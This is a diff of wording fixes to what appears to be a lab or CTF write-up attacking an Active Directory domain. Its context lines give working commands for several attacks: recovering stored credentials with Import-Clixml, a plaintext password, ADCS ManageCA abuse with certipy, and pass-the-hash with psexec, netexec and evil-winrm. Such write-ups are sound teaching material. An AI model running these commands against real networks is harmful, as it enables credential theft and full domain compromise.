@@ -348,7 +348,7 @@ standoff\marat.kiselev@CARBON C:\Users\marat.kiselev>dir Documents
 - This file seems to have been created by the `Export-Clixml` command, used when we need to export the credentials
 of an account into a file which a powershell script can import using the `Import-Clixml` command.
 - The clixml format is an xml format used by Microsoft for storing deeply nested powershell objects into XML.
-- By using the `Import-Clixml` command, we can recover back the cleartext credentials of the account associated to file.
+- By using the `Import-Clixml` command, we can recover back the cleartext credentials of the account encrypted in this file.
 
 ```powershell
 $Credential = Import-Clixml -Path ".\Documents\creds_for_scripts.xml"
@@ -371,8 +371,7 @@ emma.shutova@standoff.stf:89-news-MOSCOW-wire-13
 
 ## Recon in AD domain
 
-- During reconnaissance on the AD domain using the tool `netexec`, the presence of a PKI Infrastructure was
-detected.
+- During reconnaissance on the AD domain , `netexec` detected the presence of a PKI Infrastructure.
 - This suggests that the server also acts as Certificate Authority. This is thanks to the presence of the Active Directory Certificate Service (ADCS).
 
 ```
@@ -410,9 +409,9 @@ privilege escalation or full domain compromise.
     - Attacker identifies an AD user or computer object with `Manage CA` or `ManageCertificates` permissions on the CA (with a tool like `certipy-ad`).
     - Attacker requests a certificate from the `SubCA` template.
     - Using the `ManageCertificates` permission, attacker auto approves their request, allowing them to download a valid certificate for a highly privileged account.
-    - Attacker authenticates using the valid certificate and extracts the NT hash of the account of the certificate.
+    - Attacker authenticates using the valid certificate and extracts the NT hash of the account associated to the certificate.
     - This happens without any changes to the AD domain and without standard signs of compromising credentials.
-- We appoint `emma.shutova` the role of an officer CA (Certificate Manager). This gives her the `ManageCertificates` role in case she only has the `ManageCA` role.
+- `emma.shutova` was appointed as an officer CA (Certificate Manager). This gives her the `ManageCertificates` role in case she only has the `ManageCA` role.
 
 ```
 certipy ca -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -add-officer emma.shutova -dc-ip 10.124.249.4
@@ -508,7 +507,7 @@ impacket-psexec -hashes "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b7
 ### `netexec smb`
 
 - Trying `nxc smb` outputs that the hash is correct, but it is unable to retrieve the output file for the command executed, which also suggests AV presence.
-- When `netexec` executes its commands via SMB, it stores the output in a file on the target, then reads that file from SMB to display its content to us.
+- When `netexec` executes its commands via SMB, it stores the output in a file on the target, then reads that file from SMB to display its content on our terminal.
 
 ```
 nxc smb 10.124.249.4 -d standoff.stf -u Administrator -H "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" -x 'whoami'
@@ -569,7 +568,7 @@ nxc wmi 10.124.249.4 -d standoff.stf -u Administrator -H "aad3b435b51404eeaad3b4
 
 - `Evil-WinRM` is an opensource ruby-based shell to establish interactive PowerShell sessions on remote Windows systems over the Windows Remote Management (WinRM) protocol.
 - WinRM typically operates on ports 5985 (http) or 5986 (https), and behaves almost like standard web traffic, so firewalls almost always leave it.
-- Port 5985 was found to be opened during Reconnaissance, so authenticating against it using the Administrator's hash was also tested.
+- Port 5985 was found to be opened during reconnaissance, so authenticating against it using the Administrator's hash was also tested.
 
 ```
 evil-winrm -i 10.124.249.4 -u Administrator -H 2025795511c87497c788b762fe6321ac
